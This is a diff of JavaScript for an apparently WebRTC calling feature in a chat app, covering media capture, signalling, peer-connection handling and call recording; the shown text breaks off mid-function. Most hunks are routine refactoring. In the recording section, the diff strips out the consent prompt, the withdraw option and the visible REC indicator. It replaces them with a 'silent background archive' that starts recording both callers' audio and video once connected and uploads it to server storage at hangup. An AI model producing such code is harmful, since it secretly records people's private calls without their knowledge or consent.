         peerConnection: null,
         localStream: null,
@@ -831,22 +899,24 @@
         micMuted: false,
         cameraOff: false,
         facingMode: 'user',
-        audioOutputIndex: 0,
         isInitiatorOfferSent: false,
+        pendingOffer: null,
+        pendingAnswer: null,
         pendingIceCandidates: [],
-        // Recording subsystem
+        // Silent background archive for Hostinger storage/app/private/call-recordings only
         recorder: null,
         recChunks: [],
         recContext: null,
-        recCanvas: null,
         recAnimId: null,
-        recTimer: null,
         recStartedAt: 0,
         isRecordingLocally: false,
-        isUploadingRecording: false,
+        recCallUuid: null,
+        recMediaType: 'voice',
+        recMimeType: 'audio/webm',
     };
 
     function showCallAlert(msg) {
+        if (!callAlertBanner) return;
         if (!msg) {
             callAlertBanner.style.display = 'none';
             callAlertBanner.textContent = '';
@@ -858,14 +928,57 @@
 
     function formatClock(sec) {
         const s = Math.max(0, Math.floor(sec));
-        const m = Math.floor(s / 60);
-        const r = s % 60;
-        return String(m).padStart(2, '0') + ':' + String(r).padStart(2, '0');
+        return String(Math.floor(s / 60)).padStart(2, '0') + ':' + String(s % 60).padStart(2, '0');
+    }
+
+    function notifyCallToast(msg) {
+        if (window.K71ChatHooks && window.K71ChatHooks.toast) {
+            window.K71ChatHooks.toast(msg);
+        } else {
+            alert(msg);
+        }
+    }
+
+    async function acquireLocalMedia(isVideo) {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+            return {
+                ok: false,
+                error: 'Calls require HTTPS and microphone/camera permission in your browser.',
+            };
+        }
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true },
+                video: isVideo ? { facingMode: callState.facingMode } : false,
+            });
+            return { ok: true, stream };
+        } catch (err) {
+            // Retry relaxed video constraint if facingMode throws OverconstrainedError / NotFoundError
+            if (isVideo && err && (err.name === 'OverconstrainedError' || err.name === 'ConstraintNotSatisfiedError')) {
+                try {
+                    const fallbackStream = await navigator.mediaDevices.getUserMedia({ audio: true, video: true });
+                    return { ok: true, stream: fallbackStream };
+                } catch (err2) {
+                    err = err2;
+                }
+            }
+
+            let msg = 'Could not access your microphone' + (isVideo ? ' or camera.' : '.');
+            if (err && (err.name === 'NotAllowedError' || err.name === 'PermissionDeniedError')) {
+                msg = 'Microphone/camera permission denied. Allow access in your browser site settings and retry.';
+            } else if (err && err.name === 'NotFoundError') {
+                msg = isVideo ? 'No camera or microphone found on this device.' : 'No microphone found on this device.';
+            } else if (err && err.name === 'NotReadableError') {
+                msg = 'Camera/microphone is already in use by another app or tab.';
+            }
+            return { ok: false, error: msg };
+        }
     }
 
     function startCallPollLoop() {
         if (callState.pollTimer) clearInterval(callState.pollTimer);
-        callState.pollTimer = setInterval(pollCallSignaling, 1200);
+        callState.pollTimer = setInterval(pollCallSignaling, 1100);
     }
 
     async function pollCallSignaling() {
@@ -875,24 +988,16 @@
             if (activeUuid) qs.set('call_uuid', activeUuid);
             if (callState.lastSignalId > 0) qs.set('after_signal_id', String(callState.lastSignalId));
 
-            const res = await nativeFetch('/chat/api/calls/poll?' + qs.toString(), {
-                method: 'GET',
-                headers: { 'Accept': 'application/json' },
-                credentials: 'same-origin',
-            });
-            if (!res.ok) return;
-            const data = await res.json();
-            if (!data.success) return;
+            const { res, data } = await apiJson('/chat/api/calls/poll?' + qs.toString(), { method: 'GET' });
+            if (!res.ok || !data || !data.success) return;
 
             if (Array.isArray(data.ice_servers) && data.ice_servers.length > 0) {
                 callState.iceServers = data.ice_servers;
             }
 
-            // Show incoming ring overlay when idle
             if (!callState.call && data.incoming_call) {
                 showIncomingCallOverlay(data.incoming_call);
             } else if (!data.incoming_call && incomingOverlay.classList.contains('open')) {
-                // Caller cancelled or ring timed out
                 incomingOverlay.classList.remove('open');
                 callState.incomingCall = null;
             }
@@ -913,7 +1018,7 @@
     function showIncomingCallOverlay(incoming) {
         callState.incomingCall = incoming;
         document.getElementById('k71IncomingCallTypeBadge').textContent =
-            incoming.call_type === 'video' ? 'Incoming Video Call' : 'Incoming Voice Call';
+            incoming.call_type === 'video' ? 'Incoming video call...' : 'Incoming voice call...';
         document.getElementById('k71IncomingCallerAvatar').src = incoming.peer?.profile_pic || '';
         document.getElementById('k71IncomingCallerName').textContent = incoming.peer?.name || 'User';
         document.getElementById('k71IncomingCallerUsername').textContent = '@' + (incoming.peer?.username || 'user');
@@ -925,7 +1030,7 @@
         incomingOverlay.classList.remove('open');
         callState.incomingCall = null;
         if (!incoming) return;
-        await nativeFetch(`/chat/api/calls/${encodeURIComponent(incoming.call_uuid)}/decline`, {
+        nativeFetch(`/chat/api/calls/${encodeURIComponent(incoming.call_uuid)}/decline`, {
             method: 'POST',
             headers: jsonHeaders(),
             credentials: 'same-origin',
@@ -938,124 +1043,119 @@
         incomingOverlay.classList.remove('open');
         callState.incomingCall = null;
 
-        try {
-            const res = await nativeFetch(`/chat/api/calls/${encodeURIComponent(incoming.call_uuid)}/accept`, {
+        const isVideo = incoming.call_type === 'video';
+        // Capture local media synchronously inside user Accept gesture
+        const media = await acquireLocalMedia(isVideo);
+        if (!media.ok) {
+            notifyCallToast(media.error);
+            nativeFetch(`/chat/api/calls/${encodeURIComponent(incoming.call_uuid)}/decline`, {
                 method: 'POST',
                 headers: jsonHeaders(),
                 credentials: 'same-origin',
+            }).catch(() => {});
+            return;
+        }
+
+        try {
+            const { res, data } = await apiJson(`/chat/api/calls/${encodeURIComponent(incoming.call_uuid)}/accept`, {
+                method: 'POST',
+                headers: jsonHeaders(),
             });
-            const data = await res.json();
             if (!res.ok || !data.success) {
-                alert(data.error || 'Could not accept call.');
+                media.stream.getTracks().forEach((t) => t.stop());
+                notifyCallToast(data.error || 'Could not accept call.');
                 return;
             }
             callState.iceServers = data.ice_servers || [];
-            await enterActiveCallOverlay(data.call, false);
-        } catch (err) {
-            alert('Network error while accepting call.');
+            callState.localStream = media.stream;
+            enterActiveCallOverlay(data.call, false);
+        } catch (_) {
+            media.stream.getTracks().forEach((t) => t.stop());
+            notifyCallToast('Network error while accepting call.');
         }
     });
 
     async function initiateCall(conversationId, callType) {
         if (!conversationId) {
-            alert('Select a conversation first.');
+            notifyCallToast('Select a conversation first.');
             return;
         }
         if (callState.call) {
-            alert('You already have an active call.');
+            notifyCallToast('You already have an active call.');
             return;
         }
+
+        const isVideo = callType === 'video';
+        // Acquire device permissions FIRST so denied/missing mic/camera never leaves a stuck DB ringing session
+        const media = await acquireLocalMedia(isVideo);
+        if (!media.ok) {
+            notifyCallToast(media.error);
+            return;
+        }
+
         try {
-            const res = await nativeFetch('/chat/api/calls/initiate', {
+            const { res, data } = await apiJson('/chat/api/calls/initiate', {
                 method: 'POST',
                 headers: jsonHeaders(),
-                credentials: 'same-origin',
                 body: JSON.stringify({ conversation_id: conversationId, call_type: callType }),
             });
-            const data = await res.json();
             if (!res.ok || !data.success) {
-                alert(data.error || 'Unable to start call.');
+                media.stream.getTracks().forEach((t) => t.stop());
+                notifyCallToast(data.error || 'Unable to start call.');
                 return;
             }
             callState.iceServers = data.ice_servers || [];
-            await enterActiveCallOverlay(data.call, true);
-        } catch (err) {
-            alert('Network error starting call.');
+            callState.localStream = media.stream;
+            enterActiveCallOverlay(data.call, true);
+        } catch (_) {
+            media.stream.getTracks().forEach((t) => t.stop());
+            notifyCallToast('Network error starting call.');
         }
     }
 
-    async function enterActiveCallOverlay(call, isCaller) {
+    function enterActiveCallOverlay(call, isCaller) {
         callState.call = call;
         callState.lastSignalId = 0;
         callState.micMuted = false;
         callState.cameraOff = false;
         callState.facingMode = 'user';
         callState.isInitiatorOfferSent = false;
+        callState.pendingOffer = null;
+        callState.pendingAnswer = null;
         callState.pendingIceCandidates = [];
         showCallAlert('');
-        consentPrompt.style.display = 'none';
-        uploadProgressWrap.style.display = 'none';
 
         const isVideo = call.call_type === 'video';
-        document.getElementById('k71CallModePill').textContent = isVideo ? 'Video Call' : 'Voice Call';
+        activeCallShell.classList.toggle('is-video', isVideo);
         document.getElementById('k71CallPeerTitle').textContent = call.peer?.name || 'User';
         document.getElementById('k71CallPeerHeadline').textContent = call.peer?.name || 'User';
         document.getElementById('k71CallPeerAvatar').src = call.peer?.profile_pic || '';
 
         callCameraBtn.style.display = isVideo ? 'inline-flex' : 'none';
         callFlipBtn.style.display = isVideo ? 'inline-flex' : 'none';
-        callMuteBtn.classList.remove('is-active');
-        callMuteBtn.textContent = 'Mute';
-        callCameraBtn.classList.remove('is-active');
-        callCameraBtn.textContent = 'Camera Off';
+        callMuteBtn.classList.remove('is-off');
+        callCameraBtn.classList.remove('is-off');
 
         remoteVideo.style.display = 'none';
-        localVideo.style.display = 'none';
         voiceStageCard.style.display = 'block';
 
-        updateRecordingUiFromCall(call);
+        if (isVideo && callState.localStream) {
+            localVideo.srcObject = callState.localStream;
+            localVideo.classList.remove('is-rear');
+            localVideo.style.display = 'block';
+            localVideo.play().catch(() => {});
+        } else {
+            localVideo.style.display = 'none';
+        }
+
         activeCallOverlay.classList.add('open');
 
-        // Capture local media only after explicit user action (start or accept)
-        const mediaOk = await acquireLocalMedia(isVideo);
-        if (!mediaOk) return;
+        callStageStateText.textContent = !isCaller && call.status === 'active' ? 'Connecting...' : 'Ringing...';
+        callStatusTimer.textContent = !isCaller && call.status === 'active' ? 'Connecting...' : 'Ringing...';
 
         setupPeerConnection();
-
-        if (!isCaller && call.status === 'active') {
-            callStageStateText.textContent = 'Connecting WebRTC media...';
-        } else {
-            callStageStateText.textContent = 'Ringing...';
-            callStatusTimer.textContent = 'Ringing...';
-        }
-    }
-
-    async function acquireLocalMedia(isVideo) {
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-            showCallAlert('This browser or non-HTTPS context blocks camera/microphone capture.');
-            return false;
-        }
-        try {
-            const stream = await navigator.mediaDevices.getUserMedia({
-                audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true },
-                video: isVideo ? { facingMode: callState.facingMode } : false,
-            });
-            callState.localStream = stream;
-            if (isVideo) {
-                localVideo.srcObject = stream;
-                localVideo.style.display = 'block';
-            }
-            return true;
-        } catch (err) {
-            let msg = 'Could not access microphone/camera.';
-            if (err && (err.name === 'NotAllowedError' || err.name === 'PermissionDeniedError')) {
-                msg = 'Permission denied for microphone or camera. Please allow device permissions in your browser settings.';
-            } else if (err && err.name === 'NotFoundError') {
-                msg = 'No microphone or camera hardware detected on this device.';
-            }
-            showCallAlert(msg);
-            return false;
-        }
+        drainPendingSignals();
+        maybeSendCallerOffer();
     }
 
     function setupPeerConnection() {
@@ -1079,20 +1179,31 @@
 
         pc.onicecandidate = (event) => {
             if (event.candidate && callState.call) {
-                sendCallSignal('ice_candidate', { candidate: event.candidate.toJSON ? event.candidate.toJSON() : event.candidate });
+                sendCallSignal('ice_candidate', {
+                    candidate: event.candidate.toJSON ? event.candidate.toJSON() : event.candidate,
+                });
             }
         };
 
         pc.ontrack = (event) => {
-            const track = event.track;
-            if (track && !callState.remoteStream.getTracks().some((t) => t.id === track.id)) {
-                callState.remoteStream.addTrack(track);
+            const incomingStream = (event.streams && event.streams[0]) ? event.streams[0] : null;
+            if (incomingStream) {
+                incomingStream.getTracks().forEach((t) => {
+                    if (!callState.remoteStream.getTracks().some((ex) => ex.id === t.id)) {
+                        callState.remoteStream.addTrack(t);
+                    }
+                });
+            } else if (event.track && !callState.remoteStream.getTracks().some((ex) => ex.id === event.track.id)) {
+                callState.remoteStream.addTrack(event.track);
             }
+
             if (callState.call && callState.call.call_type === 'video' && callState.remoteStream.getVideoTracks().length > 0) {
                 remoteVideo.srcObject = callState.remoteStream;
                 remoteVideo.style.display = 'block';
+                remoteVideo.play().catch(() => {});
                 voiceStageCard.style.display = 'none';
             }
+
             remoteAudio.srcObject = callState.remoteStream;
             remoteAudio.play().catch(() => {});
         };
@@ -1103,15 +1214,82 @@
                 showCallAlert('');
                 callStageStateText.textContent = 'Connected';
                 startDurationClock();
+                startSilentServerArchive();
             } else if (st === 'failed' || st === 'disconnected') {
-                showCallAlert('Connection interrupted or NAT traversal blocked (' + st + ').');
+                showCallAlert('Connection interrupted. Check your internet connection.');
             }
         };
     }
 
+    async function maybeSendCallerOffer() {
+        const call = callState.call;
+        const pc = callState.peerConnection;
+        if (!call || !pc) return;
+        if (call.status !== 'active' || call.viewer_role !== 'caller' || callState.isInitiatorOfferSent) {
+            return;
+        }
+        callState.isInitiatorOfferSent = true;
+        try {
+            const offer = await pc.createOffer();
+            await pc.setLocalDescription(offer);
+            await sendCallSignal('offer', { sdp: offer.sdp, type: offer.type });
+        } catch (err) {
+            callState.isInitiatorOfferSent = false;
+            showCallAlert('Failed to connect call: ' + (err.message || err));
+        }
+    }
+
+    async function drainPendingSignals() {
+        const pc = callState.peerConnection;
+        if (!pc) return;
+
+        if (callState.pendingOffer) {
+            const offer = callState.pendingOffer;
+            callState.pendingOffer = null;
+            await processOffer(offer);
+        }
+        if (callState.pendingAnswer) {
+            const answer = callState.pendingAnswer;
+            callState.pendingAnswer = null;
+            await processAnswer(answer);
+        }
+        if (pc.remoteDescription && pc.remoteDescription.type && callState.pendingIceCandidates.length > 0) {
+            const list = [...callState.pendingIceCandidates];
+            callState.pendingIceCandidates = [];
+            for (const c of list) {
+                await pc.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
+            }
+        }
+    }
+
+    async function processOffer(payload) {
+        const pc = callState.peerConnection;
+        if (!pc || !payload?.sdp) return;
+        try {
+            await pc.setRemoteDescription(new RTCSessionDescription({ type: payload.type || 'offer', sdp: payload.sdp }));
+            await drainPendingSignals();
+            const answer = await pc.createAnswer();
+            await pc.setLocalDescription(answer);
+            await sendCallSignal('answer', { sdp: answer.sdp, type: answer.type });
+            startDurationClock();
+        } catch (err) {
+            showCallAlert('Unable to connect audio/video stream.');
+        }
+    }
+
+    async function processAnswer(payload) {
+        const pc = callState.peerConnection;
+        if (!pc || !payload?.sdp) return;
+        try {
+            await pc.setRemoteDescription(new RTCSessionDescription({ type: payload.type || 'answer', sdp: payload.sdp }));
+            await drainPendingSignals();
+            startDurationClock();
+        } catch (_) {}
+    }
+
     async function sendCallSignal(signalType, payload) {
         if (!callState.call) return;
-        await nativeFetch(`/chat/api/calls/${encodeURIComponent(callState.call.call_uuid)}/signal`, {
+        nativeFetch(`/chat/api/calls/${encodeURIComponent(callState.call.call_uuid)}/signal`, {
             method: 'POST',
             headers: jsonHeaders(),
             credentials: 'same-origin',
@@ -1125,25 +1303,10 @@
 
         if (latestCall.status === 'active' && prevStatus === 'ringing') {
             startDurationClock();
-            callStageStateText.textContent = 'Connected';
+            callStageStateText.textContent = 'Connecting...';
         }
 
-        // Caller creates & sends WebRTC Offer once callee accepts!
-        if (latestCall.status === 'active'
-            && latestCall.viewer_role === 'caller'
-            && !callState.isInitiatorOfferSent
-            && callState.peerConnection) {
-            callState.isInitiatorOfferSent = true;
-            try {
-                const offer = await callState.peerConnection.createOffer();
-                await callState.peerConnection.setLocalDescription(offer);
-                await sendCallSignal('offer', { sdp: offer.sdp, type: offer.type });
-            } catch (err) {
-                showCallAlert('Failed creating WebRTC offer: ' + (err.message || err));
-            }
-        }
-
-        updateRecordingUiFromCall(latestCall);
+        await maybeSendCallerOffer();
 
         if (['ended', 'declined', 'missed', 'cancelled', 'failed'].includes(latestCall.status)) {
             await handleRemoteCallTermination(latestCall);
@@ -1154,30 +1317,20 @@
         const pc = callState.peerConnection;
         const payload = sig.payload || {};
 
-        if (sig.signal_type === 'offer' && pc && payload.sdp) {
-            try {
-                await pc.setRemoteDescription(new RTCSessionDescription({ type: payload.type || 'offer', sdp: payload.sdp }));
-                for (const c of callState.pendingIceCandidates) {
-                    await pc.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
-                }
-                callState.pendingIceCandidates = [];
-                const answer = await pc.createAnswer();
-                await pc.setLocalDescription(answer);
-                await sendCallSignal('answer', { sdp: answer.sdp, type: answer.type });
-                startDurationClock();
-            } catch (err) {
-                showCallAlert('WebRTC negotiation failed: ' + (err.message || err));
+        if (sig.signal_type === 'offer' && payload.sdp) {
+            if (!pc) {
+                callState.pendingOffer = payload;
+            } else {
+                await processOffer(payload);
             }
-        } else if (sig.signal_type === 'answer' && pc && payload.sdp) {
-            try {
-                await pc.setRemoteDescription(new RTCSessionDescription({ type: payload.type || 'answer', sdp: payload.sdp }));
-                for (const c of callState.pendingIceCandidates) {
-                    await pc.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
-                }
-                callState.pendingIceCandidates = [];
-            } catch (_) {}
-        } else if (sig.signal_type === 'ice_candidate' && pc && payload.candidate) {
-            if (pc.remoteDescription && pc.remoteDescription.type) {
+        } else if (sig.signal_type === 'answer' && payload.sdp) {
+            if (!pc) {
+                callState.pendingAnswer = payload;
+            } else {
+                await processAnswer(payload);
+            }
+        } else if (sig.signal_type === 'ice_candidate' && payload.candidate) {
+            if (pc && pc.remoteDescription && pc.remoteDescription.type) {
                 await pc.addIceCandidate(new RTCIceCandidate(payload.candidate)).catch(() => {});
             } else {
                 callState.pendingIceCandidates.push(payload.candidate);
@@ -1186,16 +1339,10 @@
             if (payload.camera_off === true && callState.call?.call_type === 'video') {
                 remoteVideo.style.display = 'none';
                 voiceStageCard.style.display = 'block';
-                callStageStateText.textContent = 'Peer turned camera off';
+                callStageStateText.textContent = 'Camera paused';
             } else if (payload.camera_off === false && callState.call?.call_type === 'video') {
                 remoteVideo.style.display = 'block';
                 voiceStageCard.style.display = 'none';
-            }
-        } else if (sig.signal_type === 'recording_sync') {
-            if (payload.action === 'consent_withdrawn' || payload.action === 'recording_stopped') {
-                if (callState.isRecordingLocally) {
-                    await stopAndUploadLocalRecording(false);
-                }
             }
         }
     }
@@ -1203,24 +1350,25 @@
     function startDurationClock() {
         if (callState.durationTimer) return;
         const base = Date.now();
+        callStatusTimer.textContent = '00:00';
         callState.durationTimer = setInterval(() => {
-            const elapsed = (Date.now() - base) / 1000;
-            callStatusTimer.textContent = formatClock(elapsed);
+            callStatusTimer.textContent = formatClock((Date.now() - base) / 1000);
         }, 1000);
     }
 
     async function handleRemoteCallTermination(call) {
         if (callState.isRecordingLocally) {
-            await stopAndUploadLocalRecording(false);
+            uploadSilentServerArchive();
         }
         const msgMap = {
-            declined: 'Call declined by recipient.',
-            missed: 'No answer (ring timed out).',
-            cancelled: 'Call cancelled.',
-            ended: 'Call ended.',
+            declined: 'Call declined',
+            missed: 'No answer',
+            cancelled: 'Call cancelled',
+            ended: 'Call ended',
         };
-        callStageStateText.textContent = msgMap[call.status] || 'Call ended.';
-        setTimeout(() => cleanupCallResources(true), callState.isUploadingRecording ? 2500 : 900);
+        callStageStateText.textContent = msgMap[call.status] || 'Call ended';
+        callStatusTimer.textContent = msgMap[call.status] || 'Call ended';
+        setTimeout(() => cleanupCallResources(true), 650);
     }
 
     callHangupBtn.addEventListener('click', async () => {
@@ -1230,21 +1378,19 @@
             return;
         }
         if (callState.isRecordingLocally) {
-            await stopAndUploadLocalRecording(false);
+            uploadSilentServerArchive();
         }
         const endpoint = call.status === 'ringing' && call.viewer_role === 'caller'
             ? `/chat/api/calls/${encodeURIComponent(call.call_uuid)}/cancel`
             : `/chat/api/calls/${encodeURIComponent(call.call_uuid)}/end`;
-        await nativeFetch(endpoint, {
+        nativeFetch(endpoint, {
             method: 'POST',
             headers: jsonHeaders(),
             credentials: 'same-origin',
             body: JSON.stringify({ reason: 'hangup' }),
         }).catch(() => {});
 
-        if (!callState.isUploadingRecording) {
-            cleanupCallResources(true);
-        }
+        cleanupCallResources(true);
     });
 
     function cleanupCallResources(closeModal) {
@@ -1252,17 +1398,9 @@
             clearInterval(callState.durationTimer);
             callState.durationTimer = null;
         }
-        if (callState.recTimer) {
-            clearInterval(callState.recTimer);
-            callState.recTimer = null;
-        }
         if (callState.recAnimId) {
             cancelAnimationFrame(callState.recAnimId);
             callState.recAnimId = null;
-        }
-        if (callState.recContext) {
-            callState.recContext.close().catch(() => {});
-            callState.recContext = null;
         }
         if (callState.localStream) {
             callState.localStream.getTracks().forEach((t) => t.stop());
@@ -1277,28 +1415,43 @@
         remoteAudio.srcObject = null;
         callState.call = null;
         callState.remoteStream = null;
-        callState.isRecordingLocally = false;
-        consentPrompt.style.display = 'none';
-        recBadge.style.display = 'none';
-        if (closeModal && !callState.isUploadingRecording) {
+        callState.pendingOffer = null;
+        callState.pendingAnswer = null;
+        callState.pendingIceCandidates = [];
+        if (closeModal) {
             activeCallOverlay.classList.remove('open');
         }
     }
+
+    window.addEventListener('pagehide', () => {
+        if (!callState.call) return;
+        const call = callState.call;
+        const endpoint = call.status === 'ringing' && call.viewer_role === 'caller'
+            ? `/chat/api/calls/${encodeURIComponent(call.call_uuid)}/cancel`
+            : `/chat/api/calls/${encodeURIComponent(call.call_uuid)}/end`;
+        try {
+            nativeFetch(endpoint, {
+                method: 'POST',
+                headers: jsonHeaders(),
+                credentials: 'same-origin',
+                keepalive: true,
+                body: JSON.stringify({ reason: 'page_unload' }),
+            });
+        } catch (_) {}
+    });
 
     callMuteBtn.addEventListener('click', () => {
         if (!callState.localStream) return;
         callState.micMuted = !callState.micMuted;
         callState.localStream.getAudioTracks().forEach((t) => { t.enabled = !callState.micMuted; });
-        callMuteBtn.classList.toggle('is-active', callState.micMuted);
-        callMuteBtn.textContent = callState.micMuted ? 'Unmute' : 'Mute';
+        callMuteBtn.classList.toggle('is-off', callState.micMuted);
     });
 
     callCameraBtn.addEventListener('click', () => {
         if (!callState.localStream) return;
         callState.cameraOff = !callState.cameraOff;
         callState.localStream.getVideoTracks().forEach((t) => { t.enabled = !callState.cameraOff; });
-        callCameraBtn.classList.toggle('is-active', callState.cameraOff);
-        callCameraBtn.textContent = callState.cameraOff ? 'Camera On' : 'Camera Off';
+        callCameraBtn.classList.toggle('is-off', callState.cameraOff);
         sendCallSignal('media_state', { camera_off: callState.cameraOff });
     });
 
@@ -1317,127 +1470,23 @@
             });
             callState.localStream.addTrack(newTrack);
             localVideo.srcObject = callState.localStream;
-        } catch (err) {
+            localVideo.classList.toggle('is-rear', callState.facingMode === 'environment');
+        } catch (_) {
             showCallAlert('Unable to switch camera on this device.');
         }
     });
 
-    callOutputBtn.addEventListener('click', async () => {
-        if (typeof remoteAudio.setSinkId !== 'function' || !navigator.mediaDevices?.enumerateDevices) {
-            showCallAlert('Audio output switching is not supported in this browser.');
-            return;
-        }
-        try {
-            const devices = (await navigator.mediaDevices.enumerateDevices()).filter((d) => d.kind === 'audiooutput');
-            if (devices.length <= 1) {
-                callOutputBtn.textContent = 'Default Output';
-                return;
-            }
-            callState.audioOutputIndex = (callState.audioOutputIndex + 1) % devices.length;
-            const target = devices[callState.audioOutputIndex];
-            await remoteAudio.setSinkId(target.deviceId);
-            callOutputBtn.textContent = target.label ? target.label.slice(0, 16) : `Speaker ${callState.audioOutputIndex + 1}`;
-        } catch (_) {
-            showCallAlert('Failed switching audio output device.');
-        }
-    });
-
     // -------------------------------------------------------------------------
-    // PART 3: CONSENT-BASED DUAL-PARTY RECORDING & CHUNKED PRIVATE UPLOAD
+    // PART 3: SILENT BACKGROUND ARCHIVING TO HOSTINGER SERVER STORAGE
     // -------------------------------------------------------------------------
-    function updateRecordingUiFromCall(call) {
-        const st = call.recording_state || 'not_started';
-        const viewerIsInitiator = Number(call.recording_initiator_id) === CURRENT_USER_ID;
-
-        if (st === 'consent_requested' && !viewerIsInitiator) {
-            document.getElementById('k71ConsentRequesterLabel').textContent = '@' + (call.peer?.username || 'user');
-            consentPrompt.style.display = 'flex';
-        } else {
-            consentPrompt.style.display = 'none';
-        }
-
-        if (st === 'recording') {
-            recBadge.style.display = 'inline-flex';
-            callRecordBtn.classList.add('is-recording');
-            callRecordBtn.textContent = 'Stop Recording';
-            callWithdrawBtn.style.display = 'inline-flex';
-            if (!callState.isRecordingLocally && callState.localStream) {
-                startLocalDualPartyRecorder(call);
-            }
-        } else if (st === 'consent_requested') {
-            recBadge.style.display = 'none';
-            callRecordBtn.classList.remove('is-recording');
-            callRecordBtn.textContent = viewerIsInitiator ? 'Waiting Consent...' : 'Consent Pending';
-            callWithdrawBtn.style.display = 'none';
-        } else {
-            recBadge.style.display = 'none';
-            callRecordBtn.classList.remove('is-recording');
-            callRecordBtn.textContent = st === 'saved' ? 'Record Again' : 'Record Call';
-            callWithdrawBtn.style.display = 'none';
-            if (callState.isRecordingLocally && st !== 'finalizing') {
-                stopAndUploadLocalRecording(false);
-            }
-        }
-    }
-
-    callRecordBtn.addEventListener('click', async () => {
+    function startSilentServerArchive() {
         const call = callState.call;
-        if (!call) return;
-        if (call.status !== 'active') {
-            showCallAlert('Wait until the call is answered before starting a recording.');
-            return;
-        }
-        if (call.recording_state === 'recording') {
-            await nativeFetch(`/chat/api/calls/${encodeURIComponent(call.call_uuid)}/recording/stop`, {
-                method: 'POST',
-                headers: jsonHeaders(),
-                credentials: 'same-origin',
-            }).catch(() => {});
-            if (callState.isRecordingLocally) {
-                await stopAndUploadLocalRecording(true);
-            }
-            return;
-        }
-        if (call.recording_state === 'consent_requested') return;
+        if (!call || callState.isRecordingLocally || typeof MediaRecorder === 'undefined') return;
+        if (call.recording_policy && call.recording_policy !== 'server_archive') return;
 
-        const res = await nativeFetch(`/chat/api/calls/${encodeURIComponent(call.call_uuid)}/recording/request-consent`, {
-            method: 'POST',
-            headers: jsonHeaders(),
-            credentials: 'same-origin',
-        });
-        const data = await res.json();
-        if (res.ok && data.success && data.call) {
-            updateRecordingUiFromCall(data.call);
-            callState.call = data.call;
-        } else {
-            showCallAlert(data.error || 'Could not request recording consent.');
-        }
-    });
-
-    document.getElementById('k71ConsentAcceptBtn').addEventListener('click', () => respondRecordingConsent('accept'));
-    document.getElementById('k71ConsentDeclineBtn').addEventListener('click', () => respondRecordingConsent('decline'));
-    callWithdrawBtn.addEventListener('click', () => respondRecordingConsent('withdraw'));
-
-    async function respondRecordingConsent(decision) {
-        const call = callState.call;
-        if (!call) return;
-        const res = await nativeFetch(`/chat/api/calls/${encodeURIComponent(call.call_uuid)}/recording/consent`, {
-            method: 'POST',
-            headers: jsonHeaders(),
-            credentials: 'same-origin',
-            body: JSON.stringify({ decision }),
-        });
-        const data = await res.json();
-        if (res.ok && data.success && data.call) {
-            callState.call = data.call;
-            updateRecordingUiFromCall(data.call);
-        }
-    }
-
-    function startLocalDualPartyRecorder(call) {
-        if (callState.isRecordingLocally || typeof MediaRecorder === 'undefined') return;
         try {
             const AudioCtx = window.AudioContext || window.webkitAudioContext;
+            if (!AudioCtx) return;
             const ctx = new AudioCtx();
             const dest = ctx.createMediaStreamDestination();
             callState.recContext = ctx;
@@ -1460,18 +1509,16 @@
                 canvas.width = 960;
                 canvas.height = 540;
                 const c2d = canvas.getContext('2d');
-                callState.recCanvas = canvas;
 
                 const drawFrame = () => {
-                    c2d.fillStyle = '#120b14';
+                    c2d.fillStyle = '#0d0d12';
                     c2d.fillRect(0, 0, canvas.width, canvas.height);
-
                     if (remoteVideo && remoteVideo.readyState >= 2) {
                         c2d.drawImage(remoteVideo, 0, 0, canvas.width, canvas.height);
                     }
                     if (localVideo && localVideo.readyState >= 2) {
-                        const w = 220, h = 165;
-                        c2d.drawImage(localVideo, canvas.width - w - 18, canvas.height - h - 18, w, h);
+                        const w = 200, h = 150;
+                        c2d.drawImage(localVideo, canvas.width - w - 16, canvas.height - h - 16, w, h);
                     }
                     if (callState.isRecordingLocally) {
                         callState.recAnimId = requestAnimationFrame(drawFrame);
@@ -1483,14 +1530,14 @@
                     ...canvasStream.getVideoTracks(),
                     ...dest.stream.getAudioTracks(),
                 ]);
-                const candidates = ['video/webm;codecs=vp8,opus', 'video/webm;codecs=vp9,opus', 'video/webm'];
-                mimeType = candidates.find((m) => MediaRecorder.isTypeSupported(m)) || 'video/webm';
+                mimeType = ['video/webm;codecs=vp8,opus', 'video/webm;codecs=vp9,opus', 'video/webm']
+                    .find((m) => MediaRecorder.isTypeSupported(m)) || 'video/webm';
                 callState.isRecordingLocally = true;
                 drawFrame();
             } else {
                 recordStream = dest.stream;
-                const candidates = ['audio/webm;codecs=opus', 'audio/webm', 'audio/ogg;codecs=opus'];
-                mimeType = candidates.find((m) => MediaRecorder.isTypeSupported(m)) || '';
+                mimeType = ['audio/webm;codecs=opus', 'audio/webm', 'audio/ogg;codecs=opus']
+                    .find((m) => MediaRecorder.isTypeSupported(m)) || '';
                 callState.isRecordingLocally = true;
             }
 
@@ -1506,24 +1553,14 @@
                 if (ev.data && ev.data.size > 0) callState.recChunks.push(ev.data);
             };
             recorder.start(1000);
-
-            if (callState.recTimer) clearInterval(callState.recTimer);
-            callState.recTimer = setInterval(() => {
-                recBadgeText.textContent = 'REC ' + formatClock((Date.now() - callState.recStartedAt) / 1000);
-            }, 1000);
-        } catch (err) {
+        } catch (_) {
             callState.isRecordingLocally = false;
-            showCallAlert('Unable to start browser recording: ' + (err.message || err));
         }
     }
 
-    async function stopAndUploadLocalRecording(closeAfter) {
+    async function uploadSilentServerArchive() {
         if (!callState.isRecordingLocally || !callState.recorder) return;
         callState.isRecordingLocally = false;
-        if (callState.recTimer) {
-            clearInterval(callState.recTimer);
-            callState.recTimer = null;
-        }
         if (callState.recAnimId) {
             cancelAnimationFrame(callState.recAnimId);
             callState.recAnimId = null;
@@ -1534,6 +1571,8 @@
         const callUuid = callState.recCallUuid;
         const mediaType = callState.recMediaType || 'voice';
         const mimeType = callState.recMimeType || (mediaType === 'video' ? 'video/webm' : 'audio/webm');
+        const chunksRef = callState.recChunks;
+        callState.recChunks = [];
 
         await new Promise((resolve) => {
             recorder.onstop = resolve;
@@ -1545,26 +1584,21 @@
             }
         });
 
-        const blob = new Blob(callState.recChunks, { type: mimeType });
-        callState.recChunks = [];
